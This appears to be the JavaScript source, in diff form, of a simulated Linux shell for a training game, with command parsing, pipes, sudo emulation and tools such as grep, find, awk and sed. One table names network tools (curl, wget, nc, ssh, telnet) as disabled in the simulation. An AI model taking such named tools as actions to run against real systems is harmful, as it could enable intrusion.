+function vr(g,n){return {USER:g.user,LOGNAME:g.user,HOME:home(g),PWD:g.cwd,HOSTNAME:g.L.host,SHELL:'/bin/bash',PATH:'/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin','?':String(g.last)}[n]||''}
+function lex(g,s){const out=[];let cur=null,i=0;const push=()=>{if(cur){out.push(cur);cur=null}},W=()=>cur||(cur={v:'',q:false,g:false});
+ while(i<s.length){const c=s[i];
+  if(c===' '||c==='\t'){push();i++;continue}
+  if(c==='|'||c==='&'||c===';'){push();if(s.startsWith('||',i)){out.push({op:'||'});i+=2}else if(s.startsWith('&&',i)){out.push({op:'&&'});i+=2}else{if(c!=='&')out.push({op:c});i++}continue}
+  if(c==='>'||(c==='2'&&s[i+1]==='>'&&!cur)){push();let op='';if(c==='2'){op='2';i++}i++;op+='>';if(s[i]==='>'){op+='>';i++}if(op==='2>'&&s[i]==='&'&&s[i+1]==='1'){op='2>&1';i+=2}out.push({op});continue}
+  if(c==="'"){const j=s.indexOf("'",i+1);if(j<0)return{err:"unexpected EOF while looking for matching \x60''"};W().v+=s.slice(i+1,j);cur.q=true;i=j+1;continue}
+  if(c==='"'){let j=i+1,b='';while(j<s.length&&s[j]!=='"'){if(s[j]==='\\'&&'"\\$\x60'.includes(s[j+1])){b+=s[j+1];j+=2;continue}if(s[j]==='$'){const m=s.slice(j).match(/^\$\{?(\w+|\?)\}?/);if(m){b+=vr(g,m[1]);j+=m[0].length;continue}}b+=s[j++]}
+   if(j>=s.length)return{err:'unexpected EOF while looking for matching \x60"\''};W().v+=b;cur.q=true;i=j+1;continue}
+  if(c==='\\'){W().v+=s[i+1]||'';cur.q=true;i+=2;continue}
+  if(c==='$'){const m=s.slice(i).match(/^\$\{?(\w+|\?)\}?/);if(m){W().v+=vr(g,m[1]);i+=m[0].length;continue}}
+  if(c==='~'&&!cur&&(i+1>=s.length||' /\t;|'.includes(s[i+1]))){W().v+=home(g);i++;continue}
+  if('*?['.includes(c))W().g=true;
+  W().v+=c;i++}
+ push();return out}
+function glob(g,pat){const isA=pat.startsWith('/');let cur=[[isA?'/':g.cwd,[]]];
+ for(const c of pat.split('/')){if(!c)continue;const nx=[];
+  for(const [a,d] of cur){const j=x=>[a==='/'?'/'+x:a+'/'+x,d.concat(x)];
+   if(/[*?[]/.test(c)){const n=g.fs[a];if(!n||n.t!=='d'||!perm(g,n,4))continue;const re=globRe(c);for(const k of kids(g,a)){const b=bn(k);if(b[0]==='.'&&c[0]!=='.')continue;if(re.test(b))nx.push(j(b))}}
+   else nx.push(c==='.'||c==='..'?[norm(a+'/'+c),d.concat(c)]:j(c))}
+  cur=nx}
+ const out=cur.filter(([a])=>g.fs[a]).map(([,d])=>(isA?'/':'')+d.join('/')).sort();return out.length?out:[pat]}
+const txt=l=>typeof l==='string'?l:l.s;
+function run(g,line){const res={lines:[],act:null};let s=line.trim();touch(g);if(!s)return res;
+ if(s==='!!'||/^!\d+$/.test(s)){const h=s==='!!'?g.hist[g.hist.length-1]:g.hist[+s.slice(1)-1];if(!h){res.lines.push({s:`bash: ${s}: event not found`,c:'er'});return res}s=h;res.lines.push(s)}
+ g.hist.push(s);if(g.hist.length>300)g.hist.shift();if(!g.done)g.cmds++;
+ const toks=lex(g,s);if(toks.err){res.lines.push({s:'bash: '+toks.err,c:'er'});return res}
+ let seq=[[]];const ops=[];for(const t of toks){if(t.op===';'||t.op==='&&'||t.op==='||'){ops.push(t.op);seq.push([])}else seq[seq.length-1].push(t)}
+ let st=0;for(let i=0;i<seq.length;i++){if(i>0&&((ops[i-1]==='&&'&&st!==0)||(ops[i-1]==='||'&&st===0)))continue;if(seq[i].length)st=pipeline(g,seq[i],res);if(res.act)break}
+ g.last=st;
+ if(!/^(submit|hint|echo|man|help)\b/.test(s)){const all=res.lines.map(txt).join('\n');for(const [re,m] of g.L.clues||[])if(!g.clue[re]&&re.test(all)){g.clue[re]=1;beat(g,'found','Clue: '+m)}}
+ check(g);return res}
+function pipeline(g,toks,res){const segs=[[]];for(const t of toks){if(t.op==='|')segs.push([]);else segs[segs.length-1].push(t)}
+ let input=null,st=0;
+ for(let i=0;i<segs.length;i++){const seg=segs[i];let red=null,app=false,quiet=false,merge=false,efile=null;const args=[];
+  for(let j=0;j<seg.length;j++){const t=seg[j];
+   if(t.op==='>'||t.op==='>>'||t.op==='2>'||t.op==='2>>'){const f=seg[++j];if(!f||f.op){res.lines.push({s:"bash: syntax error near unexpected token \x60newline'",c:'er'});return 2}
+    if(t.op[0]==='2'){if(f.v==='/dev/null')quiet=true;else efile=f.v}else{red=f.v;app=t.op==='>>'}}
+   else if(t.op==='2>&1')merge=true;else if(t.op){res.lines.push({s:`bash: syntax error near unexpected token \x60${t.op}'`,c:'er'});return 2}
+   else if(t.g&&!t.q)args.push(...glob(g,t.v));else args.push(t.v)}
+  const io={in:input,out:[],err:[],pipe:i<segs.length-1||!!red,act:null};
+  if(!args.length){if(red&&red!=='/dev/null')st=writeFile(g,red,'',app,'bash',io)?0:1;else if(!red){res.lines.push({s:"bash: syntax error near unexpected token \x60|'",c:'er'});return 2}}
+  else st=call(g,args,io);
+  if(io.act)res.act=io.act;
+  if(merge){io.out.push(...io.err);io.err=[]}
+  if(efile){writeFile(g,efile,io.err.join('\n'),false,'bash',{err:[]});io.err=[]}
+  if(!quiet)res.lines.push(...io.err.map(e=>({s:e,c:'er'})));
+  if(red){if(red!=='/dev/null'&&args.length){const e2=[];if(!writeFile(g,red,io.out.map(txt).join('\n'),app,'bash',{err:e2}))st=1;res.lines.push(...e2.map(e=>({s:e,c:'er'})))}input=[]}
+  else{input=io.out.map(txt);if(i===segs.length-1)res.lines.push(...io.out)}}
+ return st}
+function call(g,a,io){const nm=a[0],rest=a.slice(1);
+ if(nm==='sudo'){const U=g.users[g.user];if(!rest.length){io.err.push('usage: sudo COMMAND');return 1}
+  if(g.user!=='root'&&!U.g.includes('sudo')){io.err.push(`${g.user} is not in the sudoers file.  This incident will be reported.`);return 1}
+  if(rest[0]==='-l'){io.out.push(`User ${g.user} may run the following commands on ${g.L.host}:`,'    (ALL : ALL) ALL');return 0}
+  if(!g.sudoOk&&g.user!=='root'){io.out.push({s:`[sudo] password for ${g.user}: (accepted, simulated)`,c:'dim'});g.sudoOk=true}
+  if(rest[0]==='-i'||rest[0]==='-s'||(rest[0]==='su'&&rest.length<=2)){g.su.push([g.user,g.cwd]);g.user='root';g.cwd='/root';io.out.push({s:'Now root. Type exit to go back to your own user.',c:'dim'});return 0}
+  const was=g.user;g.user='root';try{return call(g,rest,io)}finally{g.user=was}}
+ const f=CMD[ALIAS[nm]||nm];if(f)return f(g,rest,io,nm);
+ if(NOSIM[nm]){io.err.push(`${nm}: ${NOSIM[nm]}`);return 127}
+ if(nm.includes('/')){const p=abs(g,nm),st=look(g,p);io.err.push(st.e?`bash: ${nm}: ${st.e}`:`bash: ${nm}: running programs is not simulated here (and you should not run that)`);return 126}
+ io.err.push(`bash: ${nm}: command not found`);return 127}
+function opt(a,val=''){const f={},args=[];let end=false;
+ for(let i=0;i<a.length;i++){const s=a[i];if(end||s==='-'||s[0]!=='-'){args.push(s);continue}if(s==='--'){end=true;continue}
+  if(s.startsWith('--')){const k=s.slice(2).split('=');f[k[0]]=k.length>1?k.slice(1).join('='):true;continue}
+  for(let j=1;j<s.length;j++){const c=s[j];if(val.includes(c)){f[c]=s.slice(j+1)||a[++i]||'';break}f[c]=true}}
+ return{f,args}}
+function readable(g,x,cmd,io){const p=abs(g,x),st=look(g,p);if(st.e){io.err.push(`${cmd}: ${x}: ${st.e}`);return null}
+ if(st.n.t==='d'){io.err.push(`${cmd}: ${x}: Is a directory`);return null}if(!perm(g,st.n,4)){io.err.push(`${cmd}: ${x}: Permission denied`);return null}return st.n}
+function setC(g,p,n,c){n.c=c;delete n.sz;n.d=nowD(g);const H=g.L.on&&g.L.on.write;if(H)H(g,p)}
+function writeFile(g,x,text,app,cmd,io){const p=abs(g,x),st=look(g,p);
+ if(st.n){if(st.n.t==='d'){io.err.push(`${cmd}: ${x}: Is a directory`);return false}if(!perm(g,st.n,2)){io.err.push(`${cmd}: ${x}: Permission denied`);return false}
+  setC(g,p,st.n,app&&st.n.c?st.n.c+'\n'+text:text);return true}
+ if(st.e!=='No such file or directory'||!g.fs[par(p)]){io.err.push(`${cmd}: ${x}: ${st.e==='No such file or directory'?'No such file or directory':st.e}`);return false}
+ const d=g.fs[par(p)];if(!perm(g,d,2)){io.err.push(`${cmd}: ${x}: Permission denied`);return false}
+ g.fs[p]={t:'f',o:g.user,gr:g.user==='root'?'root':(g.users[g.user].g[0]),m:0o644,c:text,d:nowD(g)};const H=g.L.on&&g.L.on.write;if(H)H(g,p);return true}
+function gather(g,args,io,cmd){if(!args.length)return(io.in||[]).slice();let o=[];for(const x of args){const n=readable(g,x,cmd,io);if(n)o=o.concat(n.c?n.c.split('\n'):[])}return o}
+function walk(g,root,io,cmd,fn){const ra=abs(g,root),st=look(g,ra);if(st.e){io.err.push(`${cmd}: '${root}': ${st.e}`);return}
+ const disp=p=>{if(p===ra)return root;const rel=ra==='/'?p.slice(1):p.slice(ra.length+1);return root.endsWith('/')?root+rel:root+'/'+rel};
+ const go=(p,depth)=>{const n=g.fs[p];fn(p,n,disp(p),depth);if(n.t!=='d')return;if(!perm(g,n,4)||!perm(g,n,1)){io.err.push(`${cmd}: '${disp(p)}': Permission denied`);return}for(const k of kids(g,p))go(k,depth+1)};
+ go(ra,0)}
+const seg=s=>({s:s.map(x=>x[0]).join(''),seg:s});
+function hl(pre,l,re){const segs=[[pre,'dim']];let last=0;re.lastIndex=0;let m;while((m=re.exec(l))){if(!m[0].length){re.lastIndex++;continue}segs.push([l.slice(last,m.index),''],[m[0],'mt']);last=m.index+m[0].length}segs.push([l.slice(last),'']);return seg(segs)}
+
+/* ---------- commands ---------- */
+const CMD={},ALIAS={less:'cat',more:'cat',ss:'netstat',w:'who',killall:'pkill','ll':'ls'};
+const NOSIM={};
+for(const k of ['vi','vim','nano','emacs','ed'])NOSIM[k]='there is no text editor on this box. Use sed -i, or echo text > file.';
+for(const k of ['python','python3','perl','ruby','node','gcc','make'])NOSIM[k]='not installed on this box.';
+for(const k of ['ssh','scp','curl','wget','ping','nc','telnet','apt','apt-get','yum','dnf','snap','ftp'])NOSIM[k]='no network or package tools here: this box is a simulation.';
+for(const k of ['passwd','useradd','usermod','userdel','adduser','groupadd'])NOSIM[k]='account tools are not simulated here.';
+for(const k of ['cp','mv','mkdir','touch','ln','tar','zip','unzip','lsof','strings','file','stat','which','tree','journalctl','iptables','ufw','reboot','shutdown'])NOSIM[k]='not simulated on this box. Type help to see the commands you can use.';
+NOSIM.su='use sudo instead: some users here are allowed to run commands as root with it.';
+NOSIM.cls='that is a Windows command. Here it is clear.';NOSIM.dir='that is a Windows command. Here it is ls.';NOSIM.type='that one is a Windows command. Here it is cat.';
+const out=(io,s,c)=>io.out.push(c?{s,c}:s);
+CMD.pwd=(g,a,io)=>{out(io,g.cwd);return 0};
+CMD.whoami=(g,a,io)=>{out(io,g.user);return 0};
+CMD.hostname=(g,a,io)=>{out(io,g.L.host);return 0};
+CMD.uname=(g,a,io)=>{out(io,a.join('').includes('a')?`Linux ${g.L.host} 6.8.0-49-generic #49-Ubuntu SMP x86_64 GNU/Linux`:'Linux');return 0};
+CMD.date=(g,a,io)=>{out(io,`Sun Dec 13 ${hms(clock(g))} UTC 2026`);return 0};
+CMD.id=(g,a,io)=>{const u=a[0]||g.user,U=g.users[u];if(!U){io.err.push(`id: '${u}': no such user`);return 1}
+ const gid=n=>{const x=g.users[n];return x?x.uid:{sudo:27,adm:4,crontab:105,shadow:42}[n]||1000};out(io,`uid=${U.uid}(${u}) gid=${U.uid}(${U.g[0]}) groups=`+U.g.map(n=>`${gid(n)}(${n})`).join(','));return 0};
+CMD.cd=(g,a,io)=>{if(a.length>1){io.err.push('bash: cd: too many arguments');return 1}let x=a[0];if(x===undefined)x=home(g);if(x==='-'){if(!g.old){io.err.push('bash: cd: OLDPWD not set');return 1}x=g.old;out(io,x)}
+ const p=abs(g,x),st=look(g,p);if(st.e){io.err.push(`bash: cd: ${x}: ${st.e}`);return 1}if(st.n.t!=='d'){io.err.push(`bash: cd: ${x}: Not a directory`);return 1}if(!perm(g,st.n,1)){io.err.push(`bash: cd: ${x}: Permission denied`);return 1}g.old=g.cwd;g.cwd=p;return 0};
+CMD.ls=(g,a,io)=>{const{f,args}=opt(a);if(!args.length)args.push('.');let rc=0;const files=[],dirs=[];
+ for(const x of args){const p=abs(g,x),st=look(g,p);if(st.e){io.err.push(`ls: cannot access '${x}': ${st.e}`);rc=2;continue}(st.n.t==='d'&&!f.d?dirs:files).push([x,p,st.n])}
+ const cls=n=>n.t==='d'?'di':(n.m&0o111?'ex':'');
+ const show=ents=>{if(f.t)ents.sort((x,y)=>dkey(y[2].d)-dkey(x[2].d));if(f.r)ents.reverse();
+  if(f.l){const w=[0,0,0];const row=e=>{const n=e[2];const ln=n.t==='d'?2+kids(g,e[1]).filter(k=>g.fs[k].t==='d').length:1;return[mstr(n),String(ln),n.o,n.gr,f.h?hum(size(n)):String(size(n)),n.d]};
+   const rows=ents.map(row);rows.forEach(r=>{w[0]=Math.max(w[0],r[2].length);w[1]=Math.max(w[1],r[3].length);w[2]=Math.max(w[2],r[4].length)});
+   ents.forEach((e,i)=>{const r=rows[i];io.out.push(seg([[`${r[0]} ${r[1].padStart(2)} ${r[2].padEnd(w[0])} ${r[3].padEnd(w[1])} ${r[4].padStart(w[2])} ${r[5]} `,''],[e[0],cls(e[2])]]))})}
+  else if(io.pipe||f['1'])ents.forEach(e=>io.out.push(e[0]));
+  else if(ents.length){const s=[];ents.forEach((e,i)=>{if(i)s.push(['  ','']);s.push([e[0],cls(e[2])])});io.out.push(seg(s))}};
+ const srt=e=>e.sort((x,y)=>{const A=x[0].replace(/^\.+/,'').toLowerCase(),B=y[0].replace(/^\.+/,'').toLowerCase();return A<B?-1:A>B?1:x[0]<y[0]?-1:1});
+ if(files.length)show(files.map(([x,p,n])=>[x,p,n]));
+ dirs.forEach(([x,p,n],i)=>{if(args.length>1){if(files.length||i)io.out.push('');io.out.push(x+':')}
+  if(!perm(g,n,4)){io.err.push(`ls: cannot open directory '${x}': Permission denied`);rc=2;return}
+  let ents=kids(g,p).map(k=>[bn(k),k,g.fs[k]]);if(!f.a&&!f.A)ents=ents.filter(e=>e[0][0]!=='.');srt(ents);if(f.a)ents.unshift(['.',p,n],['..',par(p),g.fs[par(p)]]);
+  if(f.l)io.out.push('total '+Math.ceil(ents.reduce((s,e)=>s+size(e[2]),0)/1024));show(ents)});
+ return rc};
+CMD.cat=(g,a,io,nm)=>{const{f,args}=opt(a);if(!args.length){io.out.push(...(io.in||[]));return 0}let rc=0;
+ for(const x of args){const n=readable(g,x,nm,io);if(!n){rc=1;continue}
+  if(n.bin){out(io,'\uFFFDELF\uFFFD\uFFFD\uFFFD>\uFFFD\uFFFD@\uFFFD8\uFFFD\uFFFD\uFFFD\uFFFD\uFFFD','dim');out(io,`[${x} is a binary program, not text]`,'dim');continue}
+  (n.c?n.c.split('\n'):[]).forEach((l,i)=>io.out.push(f.n?String(i+1).padStart(6)+'  '+l:l));
+  if(n.sz>1e6&&!io.pipe)out(io,`... and ${hum(n.sz)} more. Use head or tail on files this big.`,'dim')}
+ return rc};
+function ht(g,a,io,tail){const cmd=tail?'tail':'head';let n=10,from=false;const files=[];
+ for(let i=0;i<a.length;i++){const x=a[i];let m;
+  if((m=x.match(/^-(\d+)$/)))n=+m[1];else if(x==='-n'){const v=a[++i]||'';from=v[0]==='+';n=parseInt(v.replace('+',''),10);if(isNaN(n)){io.err.push(`${cmd}: invalid number of lines: '${v}'`);return 1}}
+  else if((m=x.match(/^-n(\+?)(\d+)$/))){from=!!m[1];n=+m[2]}
+  else if(tail&&(x==='-f'||x==='-F'))out(io,'(tail -f would keep following the file. The Live feed panel does that for you here.)','dim');
+  else if(x[0]==='-'&&x.length>1){io.err.push(`${cmd}: invalid option -- '${x[1]}'`);return 1}else files.push(x)}
+ const take=ls=>tail?(from?ls.slice(Math.max(0,n-1)):ls.slice(Math.max(0,ls.length-n))):ls.slice(0,n);
+ if(!files.length){io.out.push(...take(io.in||[]));return 0}let rc=0;
+ files.forEach((x,i)=>{const nd=readable(g,x,cmd,io);if(!nd){rc=1;return}if(files.length>1){if(i)io.out.push('');io.out.push(`==> ${x} <==`)}if(nd.bin){out(io,`[${x} is binary]`,'dim');return}io.out.push(...take(nd.c?nd.c.split('\n'):[]))});return rc}
+CMD.head=(g,a,io)=>ht(g,a,io,false);CMD.tail=(g,a,io)=>ht(g,a,io,true);
+CMD.grep=(g,a,io)=>{const{f,args}=opt(a,'emABC');let pat=typeof f.e==='string'&&f.e?f.e:args.shift();if(pat==null){io.err.push('Usage: grep [OPTION]... PATTERNS [FILE]...');return 2}
+ if(f.R)f.r=true;const re=mkRe(pat,f),reg=mkRe(pat,f,true);if(!re){io.err.push('grep: Invalid regular expression');return 2}
+ const A=+(f.A||f.C||0),B=+(f.B||f.C||0),max=f.m?+f.m:1e9;const srcs=[];
+ if(!args.length){if(f.r)args.push('.');else srcs.push([null,io.in||[]])}
+ for(const x of args){if(f.r)walk(g,x,io,'grep',(p,n,d)=>{if(n.t!=='f')return;if(!perm(g,n,4)){io.err.push(`grep: ${d}: Permission denied`);return}srcs.push([d,n.bin?null:(n.c?n.c.split('\n'):[]),n.bin])});
+  else{const n=readable(g,x,'grep',io);if(n)srcs.push([x,n.bin?null:(n.c?n.c.split('\n'):[]),n.bin])}}
+ const multi=srcs.length>1||f.r;let hit=false;
+ for(const [d,ls,bin] of srcs){if(bin){if(re.test(bn(d||''))||/ELF|\x7f/.test(pat)){out(io,`grep: ${d}: binary file matches`)}continue}
+  const m=[];ls.forEach((l,i)=>{if(m.length<max&&re.test(l)!==!!f.v)m.push(i)});if(m.length)hit=true;
+  if(f.c){io.out.push((multi?d+':':'')+m.length);continue}if(f.l){if(m.length)io.out.push(d);continue}
+  const show=new Set();m.forEach(i=>{for(let k=Math.max(0,i-B);k<=Math.min(ls.length-1,i+A);k++)show.add(k)});
+  [...show].sort((x,y)=>x-y).forEach(i=>{const pre=(multi?d+':':'')+(f.n?(i+1)+':':'');const isM=m.includes(i);
+   if(io.pipe||f.v||!isM)io.out.push(pre+ls[i]);else io.out.push(hl(pre,ls[i],reg))})}
+ return hit?0:1};
+CMD.find=(g,a,io)=>{let i=0;const roots=[];while(i<a.length&&a[i][0]!=='-'&&a[i]!=='!'&&a[i]!=='(')roots.push(a[i++]);if(!roots.length)roots.push('.');
+ const T=[];let maxd=1e9,mind=0;
+ while(i<a.length){const k=a[i++],v=a[i];let neg=false;
+  if(k==='!'||k==='-not'){neg=true;continue}
+  const need=()=>{if(v===undefined){io.err.push(`find: missing argument to \x60${k}'`);return false}i++;return true};
+  if(k==='-name'||k==='-iname'){if(!need())return 1;const re=globRe(v,k==='-iname');T.push((p,n)=>re.test(bn(p)))}
+  else if(k==='-type'){if(!need())return 1;T.push((p,n)=>n.t===(v==='d'?'d':'f'))}
+  else if(k==='-user'||k==='-group'){if(!need())return 1;T.push((p,n)=>(k==='-user'?n.o:n.gr)===v)}
+  else if(k==='-perm'){if(!need())return 1;const pre=v[0]==='-'||v[0]==='/'?v[0]:'',sp=pre?v.slice(1):v;const bits=/^[0-7]+$/.test(sp)?parseInt(sp,8):chmodVal(sp.replace('=','+'),0,false);if(bits==null){io.err.push(`find: invalid mode '${v}'`);return 1}
+   T.push((p,n)=>{const m=n.m&0o7777;return pre==='-'?(m&bits)===bits:pre==='/'?(bits===0||(m&bits)>0):m===bits})}
+  else if(k==='-size'){if(!need())return 1;const m=v.match(/^([+-]?)(\d+)([ckMG]?)$/);if(!m){io.err.push(`find: invalid argument \x60${v}' to \x60-size'`);return 1}
+   const u={c:1,k:1024,M:1048576,G:GiB,'':512}[m[3]],N=+m[2];T.push((p,n)=>{const s=Math.ceil(size(n)/u);return n.t==='f'&&(m[1]==='+'?s>N:m[1]==='-'?s<N:s===N)})}
+  else if(k==='-maxdepth'){if(!need())return 1;maxd=+v}else if(k==='-mindepth'){if(!need())return 1;mind=+v}
+  else if(k==='-print')continue;
+  else if(k==='-exec'||k==='-delete'||k==='-ok'){io.err.push(`find: ${k} is not simulated here. Use the list find prints with rm or chmod.`);return 1}
+  else{io.err.push(`find: unknown predicate \x60${k}'`);return 1}
+  if(neg){const t=T.pop();T.push((p,n)=>!t(p,n))}}
+ for(const r of roots)walk(g,r,io,'find',(p,n,d,dep)=>{if(dep>maxd||dep<mind)return;if(T.every(t=>t(p,n)))io.out.push(d)});
+ return io.err.length?1:0};
+CMD.wc=(g,a,io)=>{const{f,args}=opt(a);const one=(ls,name)=>{const t=ls.join('\n');const L=ls.length,W=t.split(/\s+/).filter(Boolean).length,C=t.length+(ls.length?1:0);
+  const v=[];if(f.l)v.push(L);if(f.w)v.push(W);if(f.c||f.m)v.push(C);if(!v.length)v.push(L,W,C);io.out.push(v.map(x=>v.length>1||name?String(x).padStart(v.length>1?7:1):String(x)).join(' ')+(name?' '+name:''))};
+ if(!args.length){one(io.in||[],'');return 0}for(const x of args){const n=readable(g,x,'wc',io);if(n)one(n.c?n.c.split('\n'):[],x)}return 0};
+CMD.sort=(g,a,io)=>{const{f,args}=opt(a,'kt');let ls=gather(g,args,io,'sort');const k=f.k?parseInt(f.k,10):0,sep=typeof f.t==='string'&&f.t?f.t:null;
+ const key=l=>{if(!k)return l;const fs=sep?l.split(sep):l.trim().split(/\s+/);return fs.slice(k-1).join(sep||' ')};
+ ls.sort((x,y)=>{const A=key(x),B=key(y);if(f.n){const d=(parseFloat(A)||0)-(parseFloat(B)||0);if(d)return d}return A<B?-1:A>B?1:0});if(f.r)ls.reverse();if(f.u)ls=ls.filter((l,i)=>!i||l!==ls[i-1]);io.out.push(...ls);return 0};
+CMD.uniq=(g,a,io)=>{const{f,args}=opt(a);const ls=gather(g,args,io,'uniq');const grp=[];for(const l of ls){const t=grp[grp.length-1];if(t&&t[0]===l)t[1]++;else grp.push([l,1])}
+ for(const [l,c] of grp){if(f.d&&c<2)continue;if(f.u&&c>1)continue;io.out.push(f.c?String(c).padStart(7)+' '+l:l)}return 0};
+CMD.cut=(g,a,io)=>{const{f,args}=opt(a,'df');if(!f.f){io.err.push('cut: you must specify a list of fields, e.g. cut -d" " -f1');return 1}const d=typeof f.d==='string'&&f.d?f.d:'\t';
+ const want=[];for(const part of String(f.f).split(',')){const m=part.match(/^(\d*)-?(\d*)$/);if(!m)continue;const A=+m[1]||1,B=part.includes('-')?(+m[2]||999):A;for(let x=A;x<=B;x++)want.push(x)}
+ for(const l of gather(g,args,io,'cut')){const fs=l.split(d);io.out.push(fs.length===1?l:want.filter(x=>x<=fs.length).map(x=>fs[x-1]).join(d))}return 0};
+CMD.awk=(g,a,io)=>{let sep=null;const rest=[];for(let i=0;i<a.length;i++){const x=a[i];if(x==='-F')sep=a[++i];else if(x.startsWith('-F'))sep=x.slice(2);else rest.push(x)}
+ const prog=(rest.shift()||'').trim();const m=prog.match(/^(?:\/((?:\\.|[^/])*)\/)?\s*(?:\{\s*print\s*([^}]*?)\s*;?\s*\})?$/);
+ if(!prog||!m||(m[1]==null&&m[2]==null)){io.err.push("awk: this box understands programs like '{print $1}' or '/Failed/ {print $11}'");return 2}
+ let re=null;if(m[1]!=null){try{re=new RegExp(m[1])}catch(e){io.err.push('awk: bad regex');return 2}}
+ const parts=m[2]==null||m[2]===''?null:m[2].split(/,(?=(?:[^"]*"[^"]*")*[^"]*$)/);
+ for(const l of gather(g,rest,io,'awk')){if(re&&!re.test(l))continue;const F=sep&&sep!==' '?l.split(sep):l.trim().split(/\s+/);
+  if(!parts){io.out.push(l);continue}
+  io.out.push(parts.map(pt=>{let s='';pt.replace(/\$\(NF-(\d+)\)|\$(NF|\d+)|"([^"]*)"/g,(_,k,v,q)=>{s+=k!=null?(F[F.length-1-k]||''):q!=null?q:v==='NF'?(F[F.length-1]||''):v==='0'?l:(F[+v-1]||'');return ''});return s}).join(' '))}
+ return 0};
+CMD.sed=(g,a,io)=>{let ip=false,q=false,sc=null;const files=[];
+ for(let i=0;i<a.length;i++){const x=a[i];if(/^-i/.test(x))ip=true;else if(x==='-n')q=true;else if(x==='-e')sc=a[++i];else if(x==='-E'||x==='-r')continue;else if(sc==null)sc=x;else files.push(x)}
+ if(sc==null){io.err.push("Usage: sed [-i] [-n] SCRIPT [FILE]   e.g. sed -i '/pattern/d' file");return 1}
+ let i=0,addr=null;const bad=()=>{io.err.push(`sed: -e expression #1: this box supports /re/d, /re/p, Nd and s/old/new/[g]`);return 1};
+ const until=(d,from)=>{let j=from;while(j<sc.length&&sc[j]!==d){if(sc[j]==='\\')j++;j++}return j};
+ if(sc[0]==='/'){const j=until('/',1);if(j>=sc.length)return bad();try{addr={re:new RegExp(bre(sc.slice(1,j)))}}catch(e){return bad()}i=j+1}
+ else{const m=sc.match(/^(\d+|\$)(?:,(\d+|\$))?/);if(m){addr={a:m[1],b:m[2]||m[1]};i=m[0].length}}
+ while(sc[i]===' ')i++;const c=sc[i];let S=null;
+ if(c==='s'){const d=sc[i+1];if(!d)return bad();const j=until(d,i+2),k=until(d,j+1);if(k>=sc.length)return bad();const fl=sc.slice(k+1);
+  try{S={re:new RegExp(bre(sc.slice(i+2,j)),fl.includes('g')?'g':''),to:sc.slice(j+1,k).replace(/\\(\d)/g,'$$$1').replace(/(^|[^\\])&/g,'$1$$&')}}catch(e){return bad()}}
+ else if((c!=='d'&&c!=='p')||sc.slice(i+1).trim())return bad();
+ const apply=ls=>{const o=[];const N=ls.length;ls.forEach((l,ix)=>{const n=ix+1,num=v=>v==='$'?N:+v;const inA=!addr||(addr.re?addr.re.test(l):n>=num(addr.a)&&n<=num(addr.b));
+   if(c==='d'){if(!inA)o.push(l)}else if(c==='p'){if(!q)o.push(l);if(inA)o.push(l)}else{const r=inA?l.replace(S.re,S.to):l;if(!q)o.push(r)}});return o};
+ if(!files.length){if(ip){io.err.push('sed: no input files');return 1}io.out.push(...apply(io.in||[]));return 0}let rc=0;
+ for(const x of files){const n=readable(g,x,'sed',io);if(!n){rc=1;continue}const res=apply(n.c?n.c.split('\n'):[]);
+  if(ip){if(!perm(g,n,2)){io.err.push(`sed: couldn't open ${x} for writing: Permission denied`);rc=4;continue}setC(g,abs(g,x),n,res.join('\n'))}else io.out.push(...res)}
+ return rc};
+CMD.echo=(g,a,io)=>{let n=false,e=false;while(a.length&&/^-[neE]+$/.test(a[0])){if(a[0].includes('n'))n=true;if(a[0].includes('e'))e=true;a=a.slice(1)}
+ let s=a.join(' ');if(e)s=s.replace(/\\n/g,'\n').replace(/\\t/g,'\t');if(n&&!s)return 0;io.out.push(...s.split('\n'));return 0};
+CMD.rm=(g,a,io)=>{const{f,args}=opt(a);if(!args.length){io.err.push('rm: missing operand');return 1}let rc=0;
+ for(const x of args){const p=abs(g,x),st=look(g,p);if(st.e){if(!f.f){io.err.push(`rm: cannot remove '${x}': ${st.e}`);rc=1}continue}const n=st.n;
+  if(p==='/'){io.err.push("rm: it is dangerous to operate recursively on '/'");rc=1;continue}
+  if(n.t==='d'&&!f.r&&!f.R){io.err.push(`rm: cannot remove '${x}': Is a directory`);rc=1;continue}
+  const d=g.fs[par(p)];if(!perm(g,d,2)||(d.m&0o1000&&g.user!=='root'&&n.o!==g.user&&d.o!==g.user)){io.err.push(`rm: cannot remove '${x}': Permission denied`);rc=1;continue}
+  if(n.t==='d'&&g.user!=='root'&&Object.keys(g.fs).some(k=>k.startsWith(p+'/')&&!perm(g,g.fs[par(k)],2))){io.err.push(`rm: cannot remove '${x}': Permission denied`);rc=1;continue}
+  for(const k of Object.keys(g.fs))if(k===p||k.startsWith(p+'/')){const nn=g.fs[k];delete g.fs[k];const H=g.L.on&&g.L.on.rm;if(H)H(g,k,nn)}}
+ return rc};
+function modeCmd(g,a,io,own){const{f,args}=opt(a.map(x=>/^-[^R]/.test(x)&&!own?'\u0000'+x:x));const spec=(args.shift()||'').replace('\u0000','');const files=args.map(x=>x.replace('\u0000',''));const nm=own?'chown':'chmod';
+ if(!spec||!files.length){io.err.push(`${nm}: missing operand`);return 1}let u,gr;
+ if(own){[u,gr]=spec.split(/[:.]/);const groups=new Set(Object.values(g.users).flatMap(U=>U.g).concat(Object.keys(g.users)));
+  if(u&&!g.users[u]){io.err.push(`chown: invalid user: '${spec}'`);return 1}if(gr&&!groups.has(gr)){io.err.push(`chown: invalid group: '${spec}'`);return 1}}
+ else if(chmodVal(spec,0,false)==null){io.err.push(`chmod: invalid mode: '${spec}'`);return 1}
+ let rc=0;for(const x of files){const p=abs(g,x),st=look(g,p);if(st.e){io.err.push(`${nm}: cannot access '${x}': ${st.e}`);rc=1;continue}
+  const tg=f.R?Object.keys(g.fs).filter(k=>k===p||k.startsWith(p+'/')):[p];
+  for(const k of tg){const n=g.fs[k];if(own?g.user!=='root':(g.user!=='root'&&n.o!==g.user)){io.err.push(`${nm}: changing ${own?'ownership':'permissions'} of '${k===p?x:k}': Operation not permitted`);rc=1;continue}
+   if(own){if(u)n.o=u;if(gr!==undefined)n.gr=gr||(g.users[u]?g.users[u].g[0]:n.gr)}else n.m=chmodVal(spec,n.m,n.t==='d')}}
+ return rc}
+CMD.chmod=(g,a,io)=>modeCmd(g,a,io,false);CMD.chown=(g,a,io)=>modeCmd(g,a,io,true);
+CMD.ps=(g,a,io)=>{const fl=a.join(' ');const flat=fl.replace(/-/g,'');const all=/[eA]/.test(flat)||(flat.includes('a')&&flat.includes('x'));const full=a.some(x=>x[0]==='-'&&x.includes('f'));
